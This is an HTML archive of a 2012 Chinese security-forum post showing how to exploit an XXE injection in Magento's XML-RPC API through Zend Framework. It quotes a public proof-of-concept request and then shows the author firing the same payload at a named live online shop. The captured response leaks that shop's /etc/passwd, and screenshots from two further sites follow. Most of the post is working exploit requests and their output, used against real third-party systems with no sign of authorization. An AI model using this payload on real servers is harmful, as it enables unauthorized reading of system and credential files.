@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Magento eCommerce Platform XXE Injection利用</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Magento eCommerce Platform XXE Injection利用</h1>
+
+<div class="meta">
+
+作者：qingsh4n
+
+<br>
+
+发布时间：2012-07-25 21:19:14
+
+<br>
+
+浏览：4260
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Magento eCommerce Platform XXE Injection利用</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-07-25 21:19:14</span>
+<span class="meta_comments"><a href="articles-20576.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-5886.html" title="qingsh4n" rel="author" class="article-meta-data"><i class="fa fa-user"></i>qingsh4n</a></span>
+                        <span class="meta_eyes">4260</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">这是之前的文章，今天注册t00ls论坛顺便转过来，希望各位牛们批评指正，不知道发在哪个板块就发这里了。<br>
+<br>
+0x1<br>
+在wooyun-zone xsser的文章zend framework文件读取漏洞分析中有提及到magento，下面是其中的原文：<br>
+据@蟋蟀哥哥 在乌云上的漏洞报告提醒，一些开源软件因为使用了zend framework的xml模块功能导致存在了问题，Magento就是其中一个典型的软件，并且已经有多个在线网店证明存在这个问题。 <br>
+@蟋蟀哥哥的漏洞在这<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbugs%2Fwooyun-2010-09297" target="_blank">http://www.wooyun.org/bugs/wooyun-2010-09297</a><br>
+0x2<br>
+今天看packetstormsecurity时看到了这个漏洞的细节：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fpacketstormsecurity.org%2Ffiles%2F114710%2FMagento-eCommerce-Platform-XXE-Injection.html" target="_blank">http://packetstormsecurity.org/files/114710/Magento-eCommerce-Platform-XXE-Injection.html</a><br>
+利用方法其中也说的很明白：<br>
+Proof of concept:<br>
+-----------------<br>
+Magento uses a vulnerable Zend_XmlRpc_Server() class (Zend\XmlRpc\Server.php)<br>
+to handle XML-RPC requests. Hence it is possible to disclose arbitrary local<br>
+files from the remote system. The following HTTP POST request to the<br>
+vulnerable XmlRpc server application illustrates the exploitation of this<br>
+vulnerability:<br>
+<br>
+<div class="quote"><blockquote>POST /index.php/api/xmlrpc HTTP/1.1<br>
+Host: $host<br>
+<br>
+&lt;?xml version="1.0"?&gt;<br>
+ &lt;!DOCTYPE foo [<br>
+&nbsp;&nbsp;&lt;!ELEMENT methodName ANY &gt;<br>
+&nbsp;&nbsp;&lt;!ENTITY xxe SYSTEM "file:///etc/passwd" &gt;]&gt;<br>
+&lt;methodCall&gt;<br>
+&nbsp;&nbsp;&lt;methodName&gt;&amp;xxe;&lt;/methodName&gt;<br>
+&lt;/methodCall&gt;</blockquote></div><br>
+
+<br>
+0x3<br>
+现在到magento中文社区看看演示站点。<br>
+这里拿威风网为例：<br>
+用burp提交数据包如下：<br>
+<div class="quote"><blockquote>POST /index.php/api/xmlrpc HTTP/1.1<br>
+Host: <a href="https://www.t00ls.com/" target="_blank">www.fengbuy.com</a><br>
+Proxy-Connection: keep-alive<br>
+User-Agent: Mozilla/5.0 (Windows NT 6.1) AppleWebKit/537.1 (KHTML, like Gecko) Chrome/21.0.1155.2 Safari/537.1<br>
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8<br>
+Accept-Encoding: gzip,deflate,sdch<br>
+Accept-Language: zh-CN,zh;q=0.8<br>
+Accept-Charset: GBK,utf-8;q=0.7,*;q=0.3<br>
+Content-Length: 190<br>
+<br>
+&lt;?xml version="1.0"?&gt;<br>
+ &lt;!DOCTYPE foo [<br>
+&nbsp;&nbsp;&lt;!ELEMENT methodName ANY &gt;<br>
+&nbsp;&nbsp;&lt;!ENTITY qingshen SYSTEM "file:///etc/passwd" &gt;]&gt;<br>
+&lt;methodCall&gt;<br>
+&nbsp;&nbsp;&lt;methodName&gt;&amp;qingshen;&lt;/methodName&gt;<br>
+&lt;/methodCall&gt;</blockquote></div><br>
+
+<br>
+在burp里面返回的数据如下：<br>
+<div class="quote"><blockquote>HTTP/1.1 200 OK<br>
+Date: Fri, 13 Jul 2012 15:57:44 GMT<br>
+Server: nginx/1.2.0<br>
+Content-Type: text/xml; charset=UTF-8<br>
+X-Powered-By: PHP/5.2.14<br>
+Cache-Control: no-cache,must-revalidate<br>
+X-Via: 1.1 stsz14:8106 (Cdn Cache Server V2.0)<br>
+Connection: keep-alive<br>
+Content-Length: 3228<br>
+<br>
+&lt;?xml version="1.0" encoding="UTF-8"?&gt;<br>
+&lt;methodResponse&gt;&lt;fault&gt;&lt;value&gt;&lt;struct&gt;&lt;member&gt;&lt;name&gt;faultCode&lt;/name&gt;&lt;value&gt;&lt;int&gt;620&lt;/int&gt;&lt;/value&gt;&lt;/member&gt;&lt;member&gt;&lt;name&gt;faultString&lt;/name&gt;&lt;value&gt;&lt;string&gt;Method "root:x:0:0:root:/root:/bin/bash<br>
+bin:x:1:1:bin:/bin:/sbin/nologin<br>
+daemon:x:2:2:daemon:/sbin:/sbin/nologin<br>
+adm:x:3:4:adm:/var/adm:/sbin/nologin<br>
+lp:x:4:7:lp:/var/spool/lpd:/sbin/nologin<br>
+…..</blockquote></div><br>
+
+<br>
+下面还有好多用户，省略掉<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1207/12072521171224bce1b9854d8a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1207/12072521171224bce1b9854d8a.png" class="size-full visible animated" width="480px"></a></div><br>
+下面是两个其他站的：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1207/1207252131ac54ac17719d77f9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1207/1207252131ac54ac17719d77f9.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1207/1207252131b9181a84f43df4e4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1207/1207252131b9181a84f43df4e4.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+0x4<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.sec-consult.com%2Ffiles%2F20120626-0_zend_framework_xxe_injection.txt" target="_blank">https://www.sec-consult.com/files/20120626-0_zend_framework_xxe_injection.txt</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzone.wooyun.org%2Fcontent%2F508" target="_blank">http://zone.wooyun.org/content/508</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fpacketstormsecurity.org%2Ffiles%2F114710%2FMagento-eCommerce-Platform-XXE-Injection.html" target="_blank">http://packetstormsecurity.org/files/114710/Magento-eCommerce-Platform-XXE-Injection.html</a><br>
+<br>
+<br>
+by qingsh4n<br>
+<br>
+后面会有更多文章，希望牛们批评指正。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5886.html"><span>qingsh4n</span></a><span class="posts">2篇文章</span><span class="posts">18篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
